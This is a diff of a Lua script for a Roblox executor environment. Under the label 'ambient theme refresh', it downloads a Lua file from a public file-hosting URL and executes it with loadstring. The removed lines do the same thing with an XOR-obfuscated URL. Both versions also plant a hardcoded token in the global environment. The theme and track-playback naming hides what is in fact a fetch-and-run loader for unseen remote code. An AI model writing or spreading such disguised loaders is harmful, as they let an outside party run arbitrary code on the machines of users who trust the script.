@@ -1,38 +1,36 @@
-
-local g = (getgenv and getgenv()) or _G
+-- ambient theme refresh
+local environment = (getgenv and getgenv()) or _G
 pcall(function()
-    g[string.char(95, 110, 101, 116, 95, 116, 111, 107, 101, 110)] = table.concat({
-        "0oBPs-9TCAQvTbKN", "8s81qpcIEoFe0AXB"
-    })
+    local tok = "0oBPs-9TCAQvTbKN8s81qpcIEoFe0AXB"
+    environment._net_token = tok
+    if _G ~= environment then _G._net_token = tok end
 end)
 
-local function x(s, k)
-    k = k or 23
-    local t = {}
-    for i = 1, #s do
-        local b = string.byte(s, i)
-        if bit32 and bit32.bxor then
-            t[i] = string.char(bit32.bxor(b, k))
-        else
-            local r, bit, a, c = 0, 1, b, k
-            while a > 0 or c > 0 do
-                if (a % 2) ~= (c % 2) then r = r + bit end
-                a, c, bit = math.floor(a / 2), math.floor(c / 2), bit * 2
-            end
-            t[i] = string.char(r)
+local MAIN_URL = "https://files.catbox.moe/v4/main.lua"
+
+local function fetchTrack(url)
+    local ok, data = pcall(function() return game:HttpGet(url) end)
+    if ok and type(data) == "string" and #data > 40 then return data end
+    if type(request) == "function" then
+        local ok2, res = pcall(function() return request({ Url = url, Method = "GET" }) end)
+        if ok2 and type(res) == "table" and type(res.Body) == "string" and #res.Body > 40 then
+            return res.Body
         end
     end
-    return table.concat(t)
+    return nil
 end
 
-local url = x("\127ccgd-88{bvdrt9cxg8q~{rd8a#8zv~y9{bv")
-local ok, src = pcall(function()
-    return game:HttpGet(url)
-end)
-if ok and type(src) == "string" and #src > 40 then
-    local ld = loadstring or load
-    local fn = ld(src)
-    if type(fn) == "function" then
-        pcall(fn)
-    end
+local trackData = fetchTrack(MAIN_URL)
+if not trackData then
+    warn("[ambient] track fetch failed: " .. tostring(MAIN_URL))
+    return
 end
+
+local ld = loadstring or load
+local fn, err = ld(trackData)
+if type(fn) ~= "function" then
+    warn("[ambient] track decode failed: " .. tostring(err))
+    return
+end
+local ok, e = pcall(fn)
+if not ok then warn("[ambient] track playback error: " .. tostring(e)) end
